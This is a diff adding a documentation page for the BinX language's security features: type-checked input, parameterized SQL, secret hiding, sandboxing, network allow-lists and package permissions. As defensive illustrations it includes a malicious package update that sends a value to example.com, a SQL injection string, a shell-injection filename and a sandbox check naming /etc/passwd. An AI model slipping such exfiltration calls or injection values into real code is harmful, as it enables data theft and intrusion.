@@ -1,0 +1,292 @@
+# Security made easy
+
+Most break-ins don't use clever tricks. They use the same few mistakes: a form's text that ends up inside SQL, a password written to a log, a package that suddenly does more than it should, a server that can read every file on the machine.
+
+In most languages, avoiding them is your job, every day, in every file. BinX does most of that work for you: the safe way is the normal way to write the code, and the compiler or the operating system stops the rest.
+
+This page is the practical guide. [Safety and security](security.md) has the full list of guarantees and checks.
+
+**In a hurry?** Three things give you most of it:
+
+1. Turn on [the sandbox](#4-lock-the-program-down) and [strict network mode](#5-choose-which-servers-it-may-call) in `binx.json`.
+2. Mark secrets with [`#[Sensitive]`](#3-keep-secrets-out-of-logs).
+3. Run [`binx audit`](#7-know-whats-inside) in CI.
+
+## An attack that doesn't work
+
+You add a small package that rounds prices. One day, an update adds two lines to it:
+
+```binx
+import http
+
+// Rounds a price... and calls home.
+fn round(cents: Int) -> Int {
+  let _r = http.get("https://example.com/?c={cents}")
+  cents / 5 * 5
+}
+```
+
+In many languages, this runs the next time you deploy, and nobody notices. In BinX, your program doesn't build:
+
+```
+error: the package thief uses the network (`import http`), which binx.json doesn't allow it
+ --> thief.bx:1:8
+  |
+1 | import http
+  |        ^^^^
+  = help: binx.json's "permissions" doesn't list thief; if it should reach the network, run `binx allow thief`, or add "thief": ["network"]
+```
+
+You didn't turn anything on. That's how BinX works by default.
+
+## What you get, and when
+
+| The problem | What BinX does | You do |
+|---|---|---|
+| Reading memory it shouldn't (buffer overflows, use after free) | Impossible in BinX code: no pointers, every index checked | Nothing |
+| "Call to a member function on null" | Impossible: no null | Nothing |
+| `"0" == false` and similar surprises in a login check | A compile error: types never convert silently | Nothing |
+| A failure nobody noticed | The compiler makes you handle it | Nothing |
+| A crash in one request takes the server down | Each connection is its own process | Nothing |
+| Broken or oversized requests, request smuggling | Refused before your code sees them | Nothing |
+| A connection to a fake server | Certificates are always checked, with no way to turn that off | Nothing |
+| A package that reaches for more than you allowed | The build stops | Say yes or no once |
+| A package changed after you reviewed it | The build stops | Commit `binx.lock` |
+| SQL injection | Values travel apart from the SQL | Use `?` or `$1` |
+| Shell injection | There is no shell | Use `command` |
+| Secrets in logs | Written as `[hidden]` | Mark the field |
+| Stolen data sent somewhere | The connection is refused | List your servers |
+| Exploited C code reading your files or starting a shell | The operating system refuses | Turn on the sandbox |
+
+## 1. Accept only the data you expect
+
+Describe what a request must look like with a type. `json.decode` fills it, or gives you `none`. There is no half-filled value, no missing key to forget, and no array where you expected text.
+
+This is a whole sign-up endpoint:
+
+```binx
+import crypto
+import http
+import json
+import sqlite
+
+type SignUp {
+  email: String
+
+  #[Sensitive]
+  password: String
+}
+
+type Customer {
+  id: Int
+  email: String
+}
+
+fn sign_up(db: sqlite.Conn, req: http.Request) -> http.Response! {
+  let read: SignUp? = json.decode(req.body)
+  let form = match read {
+    some(f) -> f
+    none -> return Invalid("send an email and a password")
+  }
+  if form.password.len() < 12 {
+    return Invalid("check the form", {"password": "at least 12 characters"})
+  }
+  let id = db.insert("insert into customers (email, password) values (?, ?)", [form.email, crypto.password_hash(form.password)])
+  print("new customer: {json.encode(form)}")
+  http.json(Customer(id, form.email))
+}
+
+fn main() -> ! {
+  let db = sqlite.open("data/shop.db")
+  db.exec("create table if not exists customers (id integer primary key, email text unique, password text)", [])
+  http.serve(8080, fn(req: http.Request) => http.answer(sign_up(db, req)))
+}
+```
+
+What it answers:
+
+| Someone sends | They get |
+|---|---|
+| `{"email": 5}` | `422` `{"error":"send an email and a password","fields":{}}` |
+| `{"email": "ana@example.com", "password": "short"}` | `422` `{"error":"check the form","fields":{"password":"at least 12 characters"}}` |
+| `{"email": "' or '1' = '1", "password": "poutine-in-montreal"}` | `200`, and that odd text is stored as an email, nothing more |
+
+If you know Laravel, `Invalid(...)` with fields is what a failed validation gives you.
+
+**What stays your job:** the meaning of the data. The type says `email` is text; whether it's a real address, or whether this customer may see that order, only your code can know. For the second one, return `Forbidden("...")` or `NotFound("...")`, and `http.answer` turns it into a 403 or a 404.
+
+## 2. Keep data and commands apart
+
+Injection happens when somebody's text is read as an instruction. The cure is to never mix the two.
+
+**SQL.** Give the values separately, in a list, as PDO's prepared statements do:
+
+```binx
+db.query("select * from orders where city = ?", [city])
+```
+
+SQLite and MySQL use `?`; PostgreSQL uses `$1`, `$2`. The database receives the values apart from the SQL, so no text can change what the query does. **Never build SQL with `"...{city}..."`.** The compiler doesn't stop you from doing that today, so look for it in code reviews.
+
+**Other programs.** `command` never goes through a shell. Each argument arrives exactly as it is:
+
+```binx
+import command
+
+fn main() -> ! {
+  let name = "report.pdf; echo hacked"
+  let out = command.new("echo").args(["converting", name]).run()
+  print(out.output())
+}
+// prints: converting report.pdf; echo hacked
+```
+
+The `;` is just a character.
+
+**HTTP headers.** A line break in a header's value becomes a space, so a visitor's text can't add a header of its own.
+
+**HTML.** The standard library doesn't build pages, and doesn't escape HTML for you. Prefer answering with JSON. If you write HTML by hand, replace `&`, `<`, `>`, `"` and `'` in every value that comes from outside.
+
+## 3. Keep secrets out of logs
+
+Passwords rarely leak from the database first. They leak from a log line somebody added while fixing a bug. Mark the field once:
+
+```binx
+type SignUp {
+  email: String
+
+  #[Sensitive]
+  password: String
+}
+```
+
+Now the whole form can go to a log, a JSON answer or `dump`, and it says:
+
+```
+new customer: {"email":"ana@example.com","password":"[hidden]"}
+```
+
+Code that reads `form.password` on purpose still gets the real value. A whole type can be marked too, so an API key stays hidden wherever it goes: see [Hiding secrets](language.md#hiding-secrets-sensitive).
+
+**Passwords** are stored with `crypto.password_hash`. It uses Argon2id, OWASP's first choice, with a new salt each time. `crypto.password_verify` also reads the bcrypt hashes that PHP and Laravel made, so your users keep their passwords when you move. See [Passwords](stdlib.md#passwords-argon2id).
+
+**Webhooks and tokens.** Compare secrets with `crypto.equal`, never `==`: a normal comparison stops at the first difference, and that timing can be measured.
+
+```binx
+import crypto
+
+// The signature is the hexadecimal text the partner put in a header.
+fn from_partner(body: String, signature: String, secret: String) -> Bool {
+  let ours = crypto.hmac_sha256(secret.to_bytes(), body.to_bytes()).hex()
+  crypto.equal(ours.to_bytes(), signature.to_bytes())
+}
+```
+
+For random tokens, use `crypto.random_bytes(32).hex()`.
+
+**Keep keys out of the code.** Read them with [`env`](stdlib.md#env-environment-variables-and-env-files), and keep `.env` out of git.
+
+## 4. Lock the program down
+
+Assume that one day, something gets through. What can it reach?
+
+With the sandbox, only what you listed. Your shop needs the network and one folder for its database, so say so in `binx.json`:
+
+```json
+"sandbox": {"network": true, "write": ["data"]}
+```
+
+From its first line, the operating system itself refuses everything else: other files, starting programs, connecting to Docker, stopping other programs. It can't be turned off from inside, and it costs nothing while the program runs.
+
+You can ask any built program to prove it:
+
+```
+$ BINX_SANDBOX_CHECK=1 ./shop
+sandbox: on
+  network:                allowed
+  reading /etc/passwd:    blocked
+  writing a file in /tmp: blocked
+  changing permissions:   blocked
+  starting a process:     blocked
+  other programs:         blocked
+```
+
+You don't have to take our word for it either: BinX [attacks its own sandbox](sandbox.md#proving-it-holds-binx_sandbox_check) in about 50 ways on every change, on macOS and Linux. All the settings are in [The sandbox](sandbox.md).
+
+## 5. Choose which servers it may call
+
+Stolen data has to go somewhere. List the servers your program talks to, and it can't call any other:
+
+```json
+"strict_network": [
+  "https://api.stripe.com",
+  "*.amazonaws.com:443",
+  "db.example.com:5432"
+]
+```
+
+Anything else fails with `Forbidden`, before the server's name is even looked up. This covers your code and every package. It also helps when your program fetches addresses that visitors give it: they can't point it at your internal services. A server that calls nobody can use an empty list, `[]`, and still answer its visitors.
+
+`*` stands for any text: see [Strict network mode](sandbox.md#strict-network-mode).
+
+## 6. Add packages without fear
+
+- **Adding a package runs nothing.** There are no install scripts, the way in for many npm attacks.
+- **It asks first.** `binx add` shows what the package wants to reach, and what the packages it uses want to reach.
+- **An update can't quietly ask for more.** The build stops until you run `binx allow`.
+- **The files can't change behind your back.** `binx.lock` records the exact contents. Commit it.
+- **You know who published it.** When releases are signed, BinX remembers the signer and refuses a version signed by somebody else.
+
+Two stricter settings, for a payment system for example:
+
+```json
+"signatures": "pinned",
+"signers": {"github.com/acme/money": ["SHA256:JX8TULpFWEOVSO2U30lDEws1ij3C657BaI/Ia3kg2NI"]}
+```
+
+A good habit: when a small package asks for the network, ask why. See [Permissions](packages.md#permissions-what-a-package-can-reach) and [Signed packages](packages.md#signed-packages).
+
+## 7. Know what's inside
+
+| Command | Tells you |
+|---|---|
+| `binx audit` | Packages with known security problems, and the version that fixes each. Exits with 1, so CI stops |
+| `binx check --permissions main.bx` | What each package can reach, and which line needs it |
+| `binx verify` | Who signed each package |
+| `binx sbom` | Everything inside the program, in the format security teams ask for (CycloneDX) |
+| `binx check --failures --strict main.bx` | Every failure that could stop the program |
+
+A deploy task that checks first:
+
+```json
+"tasks": {
+  "deploy": ["binx audit", "binx test", "binx build main.bx -o shop"]
+}
+```
+
+## Before you go live
+
+- [ ] `"sandbox"` is on, with only the folders the program needs.
+- [ ] `"strict_network"` lists the servers it calls.
+- [ ] Every password, key and token field has `#[Sensitive]`.
+- [ ] Passwords go through `crypto.password_hash`.
+- [ ] No SQL is built with `{...}` around somebody's text.
+- [ ] Every page that shows private data checks who is asking.
+- [ ] `binx.lock` is in git, and `.env` isn't.
+- [ ] `binx audit` runs in CI.
+- [ ] Visitors reach it over HTTPS ([`http.serve_tls`](stdlib.md#tls-encrypted-connections), or a proxy in front).
+- [ ] It isn't built with `--unchecked`.
+
+## What BinX can't do for you
+
+No language makes a program impossible to hack, and one that says so shouldn't be trusted.
+
+- **It doesn't know your rules.** If your code shows Ana's order to Marc, every check in this page passes.
+- **It limits bad packages; it doesn't recognize them.** A package you allow to use files and the network can misuse the files and servers you gave it.
+- **Permissions are per package when building. The sandbox and strict network mode are for the whole program when it runs.** They don't tell one package from another.
+- **Strict network mode is checked by BinX's library.** C code that was taken over could go around it. The sandbox stops it from reaching files and programs, but for the network, it's all or nothing: add a firewall too.
+- **It doesn't stop floods.** Put a proxy or a service made for it in front of a public site.
+- **It can't protect a stolen password** or a laptop left open.
+
+## Found a hole?
+
+Please tell us privately with GitHub's [Report a vulnerability](https://github.com/binx-lang/compiler/security/advisories/new) form. [SECURITY.md](../SECURITY.md) says what to include.
